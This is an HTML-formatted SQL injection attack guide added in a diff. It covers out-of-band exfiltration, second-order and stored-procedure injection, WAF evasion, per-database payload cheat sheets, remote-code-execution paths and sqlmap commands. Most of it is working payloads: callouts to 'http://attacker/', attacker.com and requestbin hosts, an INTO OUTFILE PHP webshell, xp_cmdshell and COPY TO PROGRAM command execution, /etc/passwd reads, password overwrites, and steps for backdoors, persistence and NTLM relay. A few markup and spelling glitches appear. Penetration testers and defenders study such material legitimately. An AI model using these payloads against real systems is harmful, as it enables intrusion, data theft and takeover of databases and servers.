+<tr><td>MSSQL</td><td><code>OPENROWSET</code> + <code>sp_OACreate</code>/<code>sp_OAMethod</code> (WinHttp), <code>xp_cmdshell</code> + curl, <code>sp_send_dbmail</code>, <code>BULK INSERT</code></td><td><code>EXEC sp_OACreate 'MSXML2.XMLHTTP', @o OUT</code> then <code>EXEC sp_OAMethod @o,'open',NULL,'GET','http://attacker/'</code></td></tr>
+<tr><td>PostgreSQL</td><td><code>dblink</code>, <code>http</code> extension, <code>COPY ... PROGRAM</code>, <code>pg_read_file</code>, <code>lo_import</code>, <code>plpgsql RAISE NOTICE</code> to a log you tail</td><td><code>SELECT dblink_connect('host=attacker.com user=x password=y dbname=z')</code></td></tr>
+<tr><td>SQLite</td><td><code>load_extension()</code>, <code>ATTACH DATABASE</code>, shell <code>.import</code>/<code>.read</code>, <code>ATTACH</code> to a second DB</td><td><code>ATTACH DATABASE '/var/www/html/x.db' AS out</code></td></tr>
+</table></div>
+<h3>Why OOB matters</h3>
+<ul>
+<li>Response is identical but the DB made a network call &rarr; prove it with your listener (Burp Collaborator, requestbin, OAST).</li>
+<li>Works where errors, union slots and timing are all blocked.</li>
+<li>DNS-based is stealthy (no HTTP to the target's egress list) and survives strict output filters.</li>
+<li>Also used for <b>OOB data read</b>: one query &rarr; one callback per row (slow but complete).</li>
+</ul>
+</section>
+
+<!-- ================= 11 ================= -->
+<section id="s11" data-n="11"><h2>Type 7 - Second-Order SQL Injection</h2>
+<p><b>Concept:</b> the input is <i>stored safely</i> (parameterized), then later read back and <i>concatenated</i> into
+another query. The payload detonates on the <b>second</b> use, not the first.</p>
+<pre>// Registration (safe - bound as a literal)
+INSERT INTO users(name,pw) VALUES (?,?)          -- name = x' OR 1=1--
+
+// Later, in the app (unsafe - string built from the stored value)
+String q = "SELECT * FROM sessions WHERE user = '" + row.name + "' AND active=1";
+// &rarr; SELECT * FROM sessions WHERE user = 'x' OR 1=1--' AND active=1</pre>
+<h3>Where it hides</h3>
+<ul>
+<li>Report / dashboard pages that re-use stored values</li>
+<li>Profile fields rendered into another query (bio, address, signature)</li>
+<li>Cached search terms, saved filters, admin logs</li>
+<li>Stored procedures that build dynamic SQL from a table column</li>
+<li>Imported CSV / uploaded data later used in a query</li>
+</ul>
+<h3>How to find it</h3>
+<ol>
+<li>Register/insert values with quote probes: <code>x'</code>, <code>x''</code>, <code>x)--</code>, <code>x\</code>.</li>
+<li>Then <b>visit every other page</b> that could consume that value (profile, admin list, report, export, search).</li>
+<li>Look for errors, blank pages, unexpected counts, or a delayed response on the <i>second</i> request.</li>
+<li>Test on both read-back and on admin actions (delete, approve, edit).</li>
+</ol>
+<div class="note">Second-order is the #1 "I parameterized everything and still found SQLi" finding. Grep for string
+concatenation around <i>database reads</i>, not just around request parameters.</div>
+</section>
+
+<!-- ================= 12 ================= -->
+<section id="s12" data-n="12"><h2>Type 8 - Injection Inside Stored Procedures / Dynamic SQL</h2>
+<p>The procedure is a "safe wrapper" but its <b>body</b> may concatenate arguments into a string and execute it.</p>
+<h3>MSSQL</h3>
+<pre>CREATE PROC sp_search @q NVARCHAR(200)
+AS
+DECLARE @sql NVARCHAR(4000)
+SET @sql = N'SELECT * FROM users WHERE name LIKE ''%' + @q + '%'''
+EXEC(@sql)                 -- injectable!
+GO
+-- test: EXEC sp_search 'a'' OR 1=1--'</pre>
+<h3>PostgreSQL (plpgsql)</h3>
+<pre>CREATE FUNCTION f(q text) RETURNS int AS $$
+DECLARE s text;
+BEGIN
+  s := 'SELECT count(*) FROM users WHERE name = ' || quote_literal(q);   -- quote_literal = safe
+  EXECUTE s INTO ...;
+END $$ LANGUAGE plpgsql;</pre>
+<h3>MySQL</h3>
+<pre>PREPARE st FROM CONCAT('SELECT * FROM t WHERE id=', p);  -- raw concat = injectable
+EXECUTE st;                                               -- use PREPARE ... USING @p</pre>
+<h3>Oracle</h3>
+<pre>EXECUTE IMMEDIATE 'SELECT ... WHERE id = '||p INTO ...;   -- use bind: EXECUTE IMMEDIATE ... USING p</pre>
+<h4>Key checklist</h4>
+<ul>
+<li>Look for <code>EXEC()</code>, <code>sp_executesql</code>, <code>EXECUTE IMMEDIATE</code>, <code>PREPARE</code>, <code>EXECUTE INTO</code></li>
+<li>Look for string building: <code>' + @x + '</code>, <code>CONCAT(...,@x)</code>, <code>||</code>, <code>%s</code> formatting</li>
+<li>Look for <code>LIKE '%'+@q+'%'</code> (the most common dynamic-SQL bug)</li>
+<li>Look for <code>EXECUTE</code> with <code>USING</code> vs without</li>
+</ul>
+<div class="warn"><code>sp_executesql</code> with parameters is <b>safe</b>. <code>EXEC(@sql)</code> built by concat is <b>not</b>.
+Also watch for <code>IN</code> lists and <code>ORDER BY</code> built from user input inside dynamic SQL - those can never be bound.</div>
+</section>
+
+<!-- ================= 13 ================= -->
+<section id="s13" data-nd="13"><h2>Special Contexts (the ones people miss)</h2>
+<h3>Larger / IN / nested</h3>
+<pre>IN (1,2,3)        &rarr;  id IN (1,2,3)) OR 1=1--
+IN ('a','b')      &rarr;  ' OR '1'='1'  /  ')) OR 1=1--
+EXISTS (SELECT..) &rarr;  EXISTS(SELECT 1 FROM users WHERE '1'='1')
+BETWEEN / NOT IN  &rarr;  same break rules
+Nested function   &rarr;  f(id)  &rarr;  f(1) OR 1=1--</pre>
+<h3>LIKE queries (search)</h3>
+<pre>%25%25%  -- %% in LIKE
+' UNION SELECT NULL,'a',NULL FROM information_schema.tables WHERE table_name LIKE 'a%'--
+' AND SUBSTRING((SELECT table_name FROM information_schema.tables LIMIT 1),1,1)='a'--
+Escaping: LIKE 'a%b' with the input's % escaped as \% (MySQL) or ESCAPE clause</pre>
+<h3>ORDER BY / LIMIT / column-name injection</h3>
+<p>These take <b>identifiers</b>, not literals - you cannot bind them. This is the classic "parameterized but still injectable" case.</p>
+<pre>?sort=price            &rarr;  ORDER BY price            (fine)
+?sort=(CASE WHEN 1=1 THEN price ELSE id END)   &rarr;  boolean oracle
+?sort=IF(1=1,price,id)                         &rarr;  boolean oracle
+?sort=CASE WHEN (SELECT COUNT(*) FROM users)&gt;0 THEN price ELSE id END
+?dir=asc--           &rarr;  ORDER BY dir-- LIMIT 10     (comment kills the rest)
+?limit=10 PROCEDURE ...   /  ?limit=10; UPDATE ...    (stacked)
+?dir=1) OR (SELECT ...)  &rarr;  parenthesis break
+Whitelist the identifier list server-side = the real fix</pre>
+<h3>Header-based injection</h3>
+<pre>User-Agent: ' AND SLEEP(5)--
+Referer:    ' OR 1=1--
+X-Forwarded-For: 1' AND (SELECT COUNT(*) FROM users)&gt;0--
+Accept-Language: ' AND 1=1--
+Cookie:       id=1' OR '1'='1--
+Authorization: Bearer ' AND SLEEP(5)--</pre>
+<h3>JSON / XML / REST path</h3>
+<pre>{"filter":"1' OR '1'='1","limit":"10--"}
+{"q":"a%' UNION SELECT NULL,'x'--"}
+&lt;query&gt;1' AND 1=1--&lt;/query&gt;
+/api/items/1%27--   /api/items/{id}   /api/v1/users/1/</pre>
+<h3>Client-side / template</h3>
+<p>SSRS,报表 tools, Jinja templates, iReport, ETL config, "custom SQL" admin fields - all concatenate SQL.
+Flag any place a user can type raw SQL: <b>report designer, saved query, ETL field, admin panel</b>.</p>
+</section>
+
+<!-- ================= 14 ================= -->
+<section id="s14" data-n="14"><h2>The Exploitation Ladder (Basic &rarr; Advanced)</h2>
+<ol>
+<li><b>Confirm</b> - one probe + control pair. <code>'</code> vs <code>''</code>, <code>AND 1=1</code> vs <code>AND 1=2</code>.</li>
+<li><b>Classify the channel</b> - error? union? boolean? sleep? OOB?</li>
+<li><b>Fingerprint</b> - engine, version, user, DB name, OS, current schema.</li>
+<li><b>Enumerate schema</b> - DBs &rarr; tables &rarr; columns &rarr; row counts (<code>COUNT(*)</code>, <code>information_schema</code>, <code>sys.*</code>, <code>user_tables</code>, <code>sqlite_master</code>).</li>
+<li><b>Extract data</b> - one row at a time via error/union/boolean, or full dump via <code>group_concat</code>.</li>
+<li><b>Read files</b> - <code>load_file()</code>, <code>pg_read_file()</code>, <code>BULK INSERT</code>, <code>UTL_FILE</code>, <code>sp_readerrorlog</code>, <code>/etc/passwd</code>, <code>web.config</code>, <code>phpinfo</code>.</li>
+<li><b>Write files</b> - <code>INTO OUTFILE</code> webshell, <code>lo_export</code>, <code>COPY TO PROGRAM</code>, <code>sp_OACreate</code>, <code>ATTACH DATABASE</code>.</li>
+<li><b>Execute OS commands</b> - <code>xp_cmdshell</code> (MSSQL), UDF <code>sys_exec</code> (MySQL), <code>COPY PROGRAM</code> (PG), <code>DBMS_SCHEDULER</code> external job (Oracle), <code>sp_OACreate</code>.</li>
+<li><b>Escalate privileges</b> - <code>sa</code>/<code>db_owner</code>/<code>sysadmin</code>, <code>root@localhost</code>, superuser, <code>DBA</code>; then <code>GRANT</code>, add a user, backdoor.</li>
+<li><b>Pivot / lateral</b> - UNC path SMB relay (<code>xp_cmdshell</code> + <code>\\attacker\share</code> + NTML hash), loopback <code>OPENROWSET</code>, SSH/remote desktop from the DB box, credentials in the DB to hit other systems.</li>
+<li><b>Make it persistent</b> - new admin row, webshell, cron job, scheduled task, stored procedure backdoor, or a second injection point you left behind.</li>
+</ol>
+<div class="note"><b>The "modern advanced" part:</b> modern apps (ORMs, prepared statements everywhere, JSON APIs)
+push you into <b>blind + stacked + OOB + second-order</b>, where there is no error text, no visible output, and the
+data must be pulled bit-by-bit or via a callback. That's where sqlmap earns its keep.</div>
+</section>
+
+<!-- ================= 15 ================= -->
+<section id="s15" data-n="15"><h2>Filter Evasion &amp; WAF Bypass</h2>
+<h3>Whitespace / separator alternatives</h3>
+<div class="tw"><table>
+<tr><th>Technique</th><th>Payload</th></tr>
+<tr><td>Inline comment</td><td><code>UNION/**/SELECT</code>, <code>AND/**/1=1</code></td></tr>
+<tr><td>Comment split</td><td><code>UN/**/ION SEL/**/ECT</code></td></tr>
+<tr><td>Newline / tab / CR</td><td><code>UNION%0aSELECT</code>, <code>%09</code>, <code>%0D</code>, <code>%0C</code>, <code>%0B</code>, <code>%20</code></td></tr>
+<tr><td>Double URL encode</td><td><code>%25%32%37</code> = <code>%27</code> = <code>'</code></td></tr>
+<tr><td>Hex encoding</td><td><code>char(113,117,101,114,121)</code>, <code>0x7175657279</code>, <code>unhex('7175...')</code></td></tr>
+<tr><td>Concat to rebuild literals</td><td><code>concat('sel','ect')</code>, <code>'%27'&amp;'%27'</code>, <code>||'a'||'b'</code></td></tr>
+<tr><td>Case obfuscation</td><td><code>UnIoN sElEcT</code>, <code>AND/**/1=1</code></td></tr>
+<tr><td>URL-encode single chars</td><td><code>%27</code>, <code>%23</code>, <code>%2D%2D</code>, <code>%2F%2A</code></td></tr>
+<tr><td>Unicode / homoglyph</td><td><code>%u0027</code>, full-width chars, NFC-normalization tricks</td></tr>
+<tr><td>Trailing junk</td><td><code>' AND 1=1 AND '1'='1</code>, <code>' AND '1'='1'-- -</code></td></tr>
+<tr><td>Comment at end</td><td><code>-- -</code>, <code>---</code>, <code>#</code> (MySQL), <code>/*</code> + <code>*/</code>, <code>;</code> (MSSQL)</td></tr>
+</table></div>
+<h3>Keyword filter bypass</h3>
+<table>
+<tr><th>Blocked</th><th>Bypass</th></tr>
+<tr><td><code>UNION SELECT</code></td><td><code>UNION ALL SELECT</code>, <code>(SELECT ...)</code> subquery, <code>JOIN</code>, <code>IN (SELECT)</code>, <code>EXISTS</code></td></tr>
+<tr><td><code>OR</code> / <code>AND</code></td><td><code>||</code>, <code>&amp;&amp;</code>, <code>AND 1+1=2</code>, <code>OR 1=0 OR 1=1</code>, <code>XOR</code>, <code>CASE WHEN</code>, <code>IF()</code></td></tr>
+<tr><td><code>=</code></td><td><code>LIKE</code>, <code>IN</code>, <code>BETWEEN</code>, <code>&gt;</code>, <code>&lt;</code>, <code>regexp</code>, <code>!=</code>, <code>&lt;&gt;</code></td></tr>
+<tr><td><code>SELECT</code></td><td><code>(SELECT 1)</code>, <code>SELECT 1 FROM (SELECT 1)a</code>, nested <code>SELECT</code> inside <code>FROM</code></td></tr>
+<tr><td><code>information_schema</code></td><td><code>sys.*</code>, <code>mysql.*</code>, <code>pg_catalog</code>, <code>all_tables</code>, <code>user_tables</code>, <code>sqlite_master</code>, <code>SHOW TABLES</code>, <code>desc</code></td></tr>
+<tr><td><code>@@version</code></td><td><code>version()</code>, <code>SERVERPROPERTY(...)</code>, <code>banner FROM v$version</code>, <code>current_setting('server_version')</code></td></tr>
+<tr><td><code>sleep</code></td><td><code>benchmark</code>, heavy cartesian, <code>generate_series</code>, <code>WAITFOR</code>, <code>randomblob</code></td></tr>
+<tr><td><code>quote</code></td><td><code>char()</code>, <code>chr()</code>, <code>concat</code>, hex literals, <code>unhex</code>, <code>to_hex</code></td></tr>
+<tr><td><code>'</code></td><td><code>''</code> escape doubling, <code>%27</code>, <code>char(39)</code>, <code>concat(0x27)</code></td></tr>
+</table>
+<h3>sqlmap tamper scripts (one-liners)</h3>
+<pre>sqlmap -u "..." --tamper=space2comment,between,randomcase,charencode --random-agent
+--tamper=between      replaces spaces with /**/
+--tamper=space2comment
+--tamper=randomcase    randomizes case
+--tamper=charencode    encodes to CHAR()
+--tamper=charencode,unmagicquotes,versionedkeywords
+--tamper=versionedkeywords,apostropheasp,percentage,nonurandomcase</pre>
+<div class="note"><b>Never guess.</b> Test the control pair <i>after</i> obfuscation - a WAF may silently drop the
+payload so your "no difference" result is a false negative, not proof of safety.</div>
+</section>
+
+<!-- ================= 16 ================= -->
+<section id="s16" data-n="16"><h2>DB-by-DB Payload Cheat Sheet</h2>
+<h4>MySQL / MariaDB</h4>
+<pre>' AND 1=1#
+' AND 1=2#
+' UNION SELECT NULL,NULL,NULL#
+' UNION SELECT NULL,group_concat(table_name),NULL FROM information_schema.tables WHERE table_schema=database()#
+' UNION SELECT NULL,group_concat(column_name),NULL FROM information_schema.columns WHERE table_name='users'#
+' UNION SELECT NULL,group_concat(user,0x3a,password),NULL FROM mysql.user#
+' AND extractvalue(1,concat(0x7e,(SELECT user())))#
+' AND updatexml(1,concat(0x7e,(SELECT version())),1)#
+' AND (SELECT * FROM (SELECT user())a) AND exp(~(SELECT * FROM (SELECT user())b))#
+' AND SLEEP(5)#
+' AND IF(ascii(mid(user(),1,1))&gt;100,SLEEP(3),0)#
+' AND benchmark(3000000,md5('x'))#
+' ORDER BY 3#
+' UNION SELECT @@version,load_file('/etc/passwd'),NULL#
+' UNION SELECT 'a',load_file('/var/www/html/index.php'),NULL#
+SELECT '&lt;?php system($_GET[0]);?&gt;' INTO OUTFILE '/var/www/html/x.php'
+' AND 1 IN (SELECT user())#</pre>
+<h4>MS SQL Server</h4>
+<pre>' AND 1=1--
+' AND 1=CONVERT(int,(SELECT @@version))--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT NULL,table_name,NULL FROM information_schema.tables--
+' UNION SELECT NULL,group_concat(name),NULL FROM sysobjects WHERE type='U'--
+' UNION SELECT NULL,group_concat(login_name),NULL FROM sys.sysusers--
+' UNION SELECT NULL,db_name(),NULL--
+' UNION SELECT NULL,HOST_NAME(),NULL--
+'; WAITFOR DELAY '0:0:5'--
+'; IF(ascii(substring(user(),1,1))&gt;100) WAITFOR DELAY '0:0:5'--
+'; EXEC master..xp_cmdshell 'whoami'--
+'; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE--
+'; EXEC sp_OACreate 'WScript.Shell',@o OUT--
+'; EXEC sp_send_dbmail @recipients='a@b.com',@subject='x',@body=(SELECT @@version)--
+'; BULK INSERT t FROM 'C:\inetpub\wwwroot\x.php'--
+'; EXEC master..xp_cmdshell 'nslookup '+(SELECT @@version)+'.abc.requestbin.io'--
+'; SELECT * FROM OPENROWSET('SQLOLEDB','sa';'pw','SELECT @@version')--
+'; DECLARE @x varchar(8000) SET @x=CAST((SELECT @@version) AS varchar(8000)); EXEC('...')--
+'; UPDATE users SET pw='x' WHERE id=1--</pre>
+<h4>PostgreSQL</h4>
+<pre>' AND 1=1--
+' AND CAST('a'||(SELECT version()) AS INT)=1--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT NULL::text,table_name::text,NULL::text FROM information_schema.tables--
+' UNION SELECT NULL,string_agg(tablename,','),NULL FROM pg_catalog.pg_tables--
+' UNION SELECT NULL,current_user,NULL--
+' UNION SELECT NULL,current_database(),NULL--
+' UNION SELECT NULL,version(),NULL--
+' AND pg_sleep(5)--
+' AND (SELECT pg_sleep(5)) IS NOT NULL--
+' AND 1=(SELECT COUNT(*) FROM generate_series(1,1000000))--
+' AND ascii(substring((SELECT current_user),1,1))&gt;100--
+' AND (SELECT dblink_connect('host=attacker.com dbname=x')) IS NOT NULL--
+'; COPY (SELECT '') TO PROGRAM 'id &gt; /tmp/pwn'--
+'; CREATE TABLE t(a text); INSERT INTO t SELECT 'x'--
+'; UPDATE users SET pw='x' WHERE id=1--
+' AND 1=CAST((SELECT pg_read_file('/etc/passwd')) AS INT)--</pre>
+<h4>Oracle</h4>
+<pre>' AND 1=1--
+' AND (SELECT banner FROM v$version WHERE ROWNUM&lt;1) LIKE 'Oracle%'--
+' UNION SELECT NULL,NULL,NULL FROM DUAL
+' UNION SELECT NULL,banner,NULL FROM v$version
+' UNION SELECT NULL,username,NULL FROM all_users
+' UNION SELECT NULL,table_name,NULL FROM user_tables
+' UNION SELECT NULL,group_concat(column_name),NULL FROM user_tab_columns
+' UNION SELECT NULL,sys_context('USERENV','SERVER_HOST'),NULL FROM DUAL
+' UNION SELECT NULL,(SELECT banner FROM v$version WHERE ROWNUM&lt;1),NULL FROM DUAL
+' AND ctxsys.drithsx.sn(1,(SELECT banner FROM v$version WHERE ROWNUM&lt;1))&gt;1--
+' AND utl_inaddr.get_host_name((SELECT banner FROM v$version WHERE ROWNUM&lt;1))=1--
+' AND DBMS_PIPE.RECEIVE_MESSAGE('a',5)&gt;0--
+' AND dbms_lock.sleep(5)--
+' AND (SELECT COUNT(*) FROM all_tables A, all_tables B WHERE ROWNUM&lt;5000)&gt;0--
+' AND sys.dbms_utility.format_error_stack='x'--
+' UNION SELECT NULL,utl_http.request('http://attacker/'||(SELECT user()) FROM DUAL),NULL FROM DUAL
+' UNION SELECT NULL,utl_file.fopen('DIR','x','W'),NULL FROM DUAL
+' UNION SELECT NULL,(SELECT extractxml(xmltype('&lt;a&gt;'||(SELECT banner FROM v$version WHERE ROWNUM&lt;1)||'&lt;/a&gt;'),'/a')) ,NULL FROM DUAL
+' AND ascii(substr((SELECT user()),1,1))&gt;100--</pre>
+<h4>SQLite</h4>
+<pre>' AND 1=1--
+' AND 1 LIKE '%'||randomblob(100000000)||'%'--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT NULL,name,NULL FROM sqlite_master WHERE type='table'
+' UNION SELECT NULL,group_concat(sql),NULL FROM sqlite_master
+' UNION SELECT NULL,sqlite_version(),NULL--
+' UNION SELECT NULL,(SELECT group_concat(name) FROM pragma_table_info('users')),NULL--
+' AND json_extract(1,(SELECT sqlite_version()))--
+'; CREATE TABLE t(a text); INSERT INTO t VALUES('x')--
+'; ATTACH DATABASE '/var/www/html/x.db' AS out--
+'; UPDATE users SET pw='x' WHERE id=1--
+' AND (SELECT count(*) FROM users)&gt;0--</pre>
+</section>
+
+<!-- ================= 17 ================= -->
+<section id="s17" data-n="17"><h2>Privilege Escalation &amp; RCE Paths</h2>
+<div class="tw"><table>
+<tr><th>Engine</th><th>OS shell / RCE</th><th>Requires</th><th>Notes</th></tr>
+<tr><td>MySQL</td><td>UDF <code>sys_exec</code>/<code>sys_eval</code> (lib_mysqludf_sys), <code>INTO OUTFILE</code> webshell</td><td>FILE privilege, <code>secure_file_priv</code> off, plugin dir writable</td><td>Webshell &rarr; shell; also <code>sys_eval</code> via <code>CREATE FUNCTION</code></td></tr>
+<tr><td>MSSQL</td><td><code>xp_cmdshell</code>, <code>sp_OACreate</code>, <code>sp_OAMethod</code>, <code>BULK INSERT</code>, SQL Agent jobs</td><td><code>sysadmin</code> / <code>dbcreator</code>, <code>xp_cmdshell</code> enabled</td><td>Most direct RCE; also <code>sp_configure</code> to turn it on</td></tr>
+<tr><td>PostgreSQL</td><td><code>COPY ... TO PROGRAM</code>, <code>pg_read_file</code>/<code>pg_write_file</code>, <code>plpython</code>, <code>lo_export</code>, <code>pg_execute</code></td><td>Superuser (or specific language perms)</td><td><code>COPY TO PROGRAM 'id'</code> is the clean one-liner</td></tr>
+<tr><td>Oracle</td><td><code>DBMS_SCHEDULER.EXTERNAL_JOB</code>, <code>DBMS_EXPORT_EXTENSION.GET_DOMAIN_INDEX_TABLES</code> (older), <code>UTL_FILE</code> + dir object, Java stored procs, <code>DBMS_JVM</code></td><td><code>DBA</code> / object privileges + dir objects</td><td>Java procs and external jobs are the reliable RCE</td></tr>
+<tr><td>SQLite</td><td><code>load_extension()</code>, <code>ATTACH DATABASE</code> (write), shell <code>.import</code>/<code>.read</code></td><td>File system access</td><td>Common in mobile / embedded apps</td></tr>
+</table></div>
+<h3>Escalation checklist</h3>
+<ul>
+<li>Is the DB account <code>root</code>/<code>sa</code>/<code>postgres</code>/<code>DBA</code>? &rarr; full power</li>
+<li>Can it read <code>/etc/passwd</code>, <code>/etc/shadow</code>, <code>web.config</code>, <code>phpinfo</code>, <code>application.yml</code>?</li>
+<li>Can it write to the web root? &rarr; webshell &rarr; shell</li>
+<li>Can it reach the network? &r1212; DNS/HTTP egress, UNC SMB relay to capture NTML hashes, loopback <code>OPENROWSET</code></li>
+<li>Are credentials stored in the DB for other systems? &rarr; reuse them (SSH keys, API tokens, other DBs)</li>
+</ul>
+<div class="note"><b>Modern advanced pattern:</b> no <code>xp_cmdshell</code>, no <code>load_file</code>, everything
+parameterized &rarr; the only channel is <b>boolean-blind + OOB DNS/HTTP + second-order</b>. sqlmap's
+<code>--technique=BQ</code> and <code>--dns-domain</code> exist precisely for this.</div>
+</section>
+
+<!-- ================= 18 ================= -->
+<section id="s18" data-n="18"><h2>Best Tools for Enumerating SQL</h2>
+<h3>#1 - sqlmap (the workhorse)</h3>
+<pre># Basic enumeration ladder
+sqlmap -u "http://site/item.php?id=1" --batch --dbs
+sqlmap -u "..." -D appdb --tables
+sqlmap -u "..." -D appdb -T users --columns
+sqlmap -u "..." -D appdb -T users --dump
+sqlmap -u "..." --current-user --is-dba --hostname --banner
+sqlmap -u "..." --os-shell --sql-shell --file-read=/etc/passwd --file-write=x.php --file-dest=/var/www/html/x.php
+
+# Technique control (B,E,U,S,T,Q)
+sqlmap -u "..." --technique=BEUSTQ          # all
+sqlmap -u "..." --technique=BQ             # blind + OOB (WAF-heavy targets)
+sqlmap -u "..." --technique=E               # error only
+sqlmap -u "..." --technique=T --threads=5 --delay=1
+
+# Aggression
+sqlmap -u "..." --level=5 --risk=3 --random-agent --retries=3 --timeout=30
+sqlmap -u "..." --tamper=space2comment,between,randomcase
+sqlmap -u "..." --dbms=mysql --batch --dump --csv --txt
+
+# POST / headers / JSON / cookies
+sqlmap -u "http://site/login.php" --data="u=x&amp;p=y" --batch
+sqlmap -r request.txt --batch --dbs                 # Burp/ZAP proxy request
+sqlmap -u "..." --headers="User-Agent: ' OR 1=1--"  # header injection
+sqlmap -u "..." --cookie="id=1" --batch
+sqlmap -u "..." --proxy=http://127.0.0.1:8080       # through Burp
+
+# Dump control
+sqlmap -u "..." --dump --start=1 --stop=20
+sqlmap -u "..." --dump-all --exclude=users,logs
+sqlmap -u "..." --search -T users --password
+sqlmap -u "..." --current-user --hashes --crack
+
+# OOB
+sqlmap -u "..." --dns-domain=abc.requestbin.io --technique=Q</pre>
+<div class="tw"><table>
+<tr><th>Flag</th><th>Purpose</th></tr>
+<tr><td><code>--dbs / -D / -T / -C / --dump</code></td><td>Navigate the hierarchy</td></tr>
+<tr><td><code>--technique=BEUSTQ</code></td><td>Force/limit channel</td></tr>
+<tr><td><code>--level / --risk</code></td><td>Test depth (level 1-5) &amp; test strength (risk 1-3)</td></tr>
+<tr><td><code>--tamper</code></td><td>Obfuscation scripts for WAFs</td></tr>
+<tr><td><code>--random-agent</code>, <code>--user-agent</code></td><td>Stealth / header testing</td></tr>
+<tr><td><code>--prefix / --suffix</code></td><td>Wrap the injection (e.g. <code>--prefix="')"</code>, <code>--suffix="--"</code>)</td></tr>
+<tr><td><code>--current-user --is-dba --banner --hostname</code></td><td>Fingerprint</td></tr>
+<tr><td><code>--os-shell --os-cmd --sql-shell</code></td><td>Interactive shell</td></tr>
+<tr><td><code>--file-read --file-write --file-dest</code></td><td>File ops</td></tr>
+<tr><td><code>--dump --csv --txt --sqlite</code></td><td>Export formats</td></tr>
+<tr><td><code>--dbms</code></td><td>Skip engine guessing</td></tr>
+<tr><td><code>--proxy --batch --non-interactive</code></td><td>Automation / CI</td></tr>
+<tr><td><code>--dns-domain</code></td><td>OOB DNS channel</td></tr>
+<tr><td><code>--threads --delay --timeout --retries</code></td><td>Speed / reliability for blind</td></tr>
+</table></div>
+
+<h3>#2 - Burp Suite (manual enumeration)</h3>
+<ul>
+<li><b>Repeater</b> - edit the request, watch the error/boolean delta. Best for learning the engine.</li>
+<li><b>Intruder</b> - Sniper (one var), Bait (single var, many payloads), Pitchfork (2 vars), Cluster Bomb (many vars). Use for charset brute-force in blind SQLi.</li>
+<li><b>Turbo Intruder</b> - Java, fast, parallel - for <i>per-character</i> extraction of long strings.</li>
+<li><b>Active scanner</b> - finds SQLi automatically (passive detection + active testing).</li>
+<li><b>HTTP history + search</b> - find every param, then test all of them.</li>
+<li><b>Logger / Collaborator</b> - proves OOB (DNS/HTTP callbacks).</li>
+</ul>
+
+<h3>#3 - Other enumeration tools</h3>
+<div class="tw"><table>
+<tr><th>Tool</th><th>Use</th><th>Notes</th></tr>
+<tr><td><b>sqlmap</b></td><td>Full enumeration + dump + RCE</td><td>Default choice; scriptable</td></tr>
+<tr><td><b>sqlninja</b></td><td>Blind/MySQL-focused, stacked + UDP backchannel</td><td>Older, niche (MySQL)</td></tr>
+<tr><td><b>DSSQL</b></td><td>Multi-DB enumeration, MSSQL/MySQL/PG/SQLite/Oracle</td><td>Scriptable, older but broad</td></tr>
+<tr><td><b>Havij</b></td><td>GUI enumeration, dump, "one click"</td><td>Windows; not maintained, still used</td></tr>
+<tr><td><b>jSQL / SQLi-Takeover</b></td><td>GUI dump helpers</td><td>Legacy</td></tr>
+<tr><td><b>ffuf / wfuzz</b></td><td>Param &amp; endpoint discovery (find the injectable params first)</td><td>ffuf is the modern choice</td></tr>
+<tr><td><b>Arjun</b></td><td>HTTP param discovery (fuzz param names)</td><td>Feeds sqlmap</td></tr>
+<tr><td><b>Dalfox</b></td><td>Fast SQLi/XSS scanner (headless, parallel)</td><td>Great for bulk scanning</td></tr>
+<tr><td><b>Nuclei</b></td><td>Template-based SQLi detection in CI</td><td>Templates for error-based &amp; blind</td></tr>
+<tr><td><b>OWASP ZAP</b></td><td>Passive+active SQLi scan, spidering</td><td>Free, good for CI/CD</td></tr>
+<tr><td><b>HackBar / Wappalyzer / WhatWaf</b></td><td>Quick manual injection &amp; WAF/tech fingerprint</td><td>Browser extension</td></tr>
+<tr><td><b>sqlmap-payloads.py</b></td><td>Payload list for fuzzing</td><td>Bundled in sqlmap</td></tr>
+</table></div>
+
+<h3>#4 - DB clients for post-exploitation</h3>
+<div class="tw"><table>
+<tr><th>Engine</th><th>Shell</th><th>Useful commands</th></tr>
+<tr><td>MySQL</td><td><code>mysql</code></td><td><code>SHOW DATABASES;</code>, <code>SHOW TABLES;</code>, <code>DESC t;</code>, <code>SELECT ... FROM information_schema.tables;</code>, <code>SHOW GRANTS;</code></td></tr>
+<tr><td>MSSQL</td><td><code>sqlcmd</code>, SSMS, <code>sqlcmd -S host -U sa -P x -Q "...</code>"</td><td><code>sp_tables</code>, <code>sysobjects</code>, <code>sp_help</code>, <code>EXEC sp_columns</code></td></tr>
+<tr><td>PostgreSQL</td><td><code>psql</code></td><td><code>\l</code>, <code>\dt</code>, <code>\d t</code>, <code>SELECT * FROM pg_tables;</code>, <code>SELECT * FROM pg_settings;</code></td></tr>
+<tr><td>Oracle</td><td><code>sqlplus</code></td><td><code>SELECT * FROM user_tables;</code>, <code>DESC t;</code>, <code>SELECT * FROM v$version;</code></td></tr>
+<tr><td>SQLite</td><td><code>sqlite3</code></td><td><code>.tables</code>, <code>.schema</code>, <code>.dump</code>, <code>SELECT * FROM sqlite_master;</code></td></tr>
+<tr><td>Any</td><td><b>DBeaver</b>, <b>HeidiSQL</b>, <b>SQLWorkbench</b></td><td>GUI browsing, export, ER diagrams</td></tr>
+</table></div>
+
+<h3>#5 - Wordlists &amp; payload sources</h3>
+<div class="tw"><table>
+<tr><th>Source</th><th>Contents</th></tr>
+<tr><td><b>SecLists</b> (<code>Fuzzing.txt</code>, <code>SQLi.txt</code>)</td><td>Generic + SQLi payload wordlists</td></tr>
+<tr><td><b>PayloadsAllTheThings</b></td><td>SQLi cheat sheet per DB + bypass list</td></tr>
+<tr><td><b>sqlmap/data/xml/&lt;db&gt;.xml</b></td><td>Engine-specific functions, versions, fingerprints</td></tr>
+<tr><td><b>SQLMap tamper/</b></td><td>All obfuscation scripts + source</td></tr>
+<tr><td><b>OWASP SQL Injection Prevention Cheat Sheet</b></td><td>Defensive patterns</td></tr>
+</table></div>
+
+<h3>#6 - Recommended workflow</h3>
+<pre>1. Discover params           - ffuf / Arjun / Burp spider / JS review
+2. Probe manually            - '  ''  \  --  AND 1=1  AND 1=2   (Repeater)
+3. Identify channel          - error? boolean? sleep? OOB?
+4. Fingerprint               - @@version / SERVERPROPERTY / version() / v$version / sqlite_version()
+5. Column count + UNION slots - ORDER BY N, then NULL fill
+6. Schema enumerate          - information_schema / sys.* / pg_catalog / user_tables / sqlite_master
